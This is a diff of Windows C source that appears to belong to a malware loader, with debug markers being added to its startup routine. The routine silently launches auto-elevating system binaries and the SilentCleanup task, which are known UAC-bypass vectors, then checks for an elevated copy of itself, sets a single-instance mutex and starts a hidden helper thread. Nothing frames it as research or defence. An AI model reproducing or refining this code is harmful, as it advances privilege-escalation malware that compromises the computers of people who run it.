@@ -859,26 +859,26 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             if (CreateProcessW(0, c2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s2, &p2)) { CloseHandle(p2.hThread); CloseHandle(p2.hProcess); } } _mk("D2");
           { STARTUPINFOW s3; ZeroMemory(&s3, sizeof(s3)); s3.cb = sizeof(s3); PROCESS_INFORMATION p3;
             WCHAR c3[32]; lstrcpyW(c3, L"eventvwr.exe");
-            if (CreateProcessW(0, c3, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s3, &p3)) { CloseHandle(p3.hThread); CloseHandle(p3.hProcess); } }
+            if (CreateProcessW(0, c3, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s3, &p3)) { CloseHandle(p3.hThread); CloseHandle(p3.hProcess); } } _mk("c3");
           { STARTUPINFOW s4; ZeroMemory(&s4, sizeof(s4)); s4.cb = sizeof(s4); PROCESS_INFORMATION p4;
             WCHAR c4[32]; lstrcpyW(c4, L"mmc.exe");
-            if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } }
+            if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } } _mk("c4");
           { STARTUPINFOW s6; ZeroMemory(&s6, sizeof(s6)); s6.cb = sizeof(s6); PROCESS_INFORMATION p6;
             WCHAR c6[32]; lstrcpyW(c6, L"WSReset.exe");
-            if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } }
+            if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } } _mk("c6");
           { STARTUPINFOW s7; ZeroMemory(&s7, sizeof(s7)); s7.cb = sizeof(s7); PROCESS_INFORMATION p7;
             WCHAR c7[64]; lstrcpyW(c7, L"usoclient.exe StartScan");
-            if (CreateProcessW(0, c7, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s7, &p7)) { CloseHandle(p7.hThread); CloseHandle(p7.hProcess); } }
+            if (CreateProcessW(0, c7, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s7, &p7)) { CloseHandle(p7.hThread); CloseHandle(p7.hProcess); } } _mk("c7");
           { STARTUPINFOW s8; ZeroMemory(&s8, sizeof(s8)); s8.cb = sizeof(s8); PROCESS_INFORMATION p8;
             WCHAR c8[128]; lstrcpyW(c8, L"schtasks.exe /run /tn \\Microsoft\\Windows\\DiskCleanup\\SilentCleanup /I");
-            if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } }
+            if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } } _mk("c8");
           { STARTUPINFOW s9; ZeroMemory(&s9, sizeof(s9)); s9.cb = sizeof(s9); PROCESS_INFORMATION p9;
             WCHAR c9[32]; lstrcpyW(c9, L"fodhelper.exe");
-            if (CreateProcessW(0, c9, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s9, &p9)) { CloseHandle(p9.hThread); CloseHandle(p9.hProcess); } }
+            if (CreateProcessW(0, c9, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s9, &p9)) { CloseHandle(p9.hThread); CloseHandle(p9.hProcess); } } _mk("c9");
           { STARTUPINFOW sA2; ZeroMemory(&sA2, sizeof(sA2)); sA2.cb = sizeof(sA2); PROCESS_INFORMATION pA2;
             WCHAR cA2[32]; lstrcpyW(cA2, L"dccw.exe");
-            if (CreateProcessW(0, cA2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sA2, &pA2)) { CloseHandle(pA2.hThread); CloseHandle(pA2.hProcess); } }
- { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA;  { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); if (el) ExitProcess(0); }
+            if (CreateProcessW(0, cA2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &sA2, &pA2)) { CloseHandle(pA2.hThread); CloseHandle(pA2.hProcess); } } _mk("cA2");
+ { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA;  { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); _mk("W1"); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); if (el) ExitProcess(0); }
       }
       { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS);
       CreateThread(0, 0, _excl_thread, 0, 0, 0);
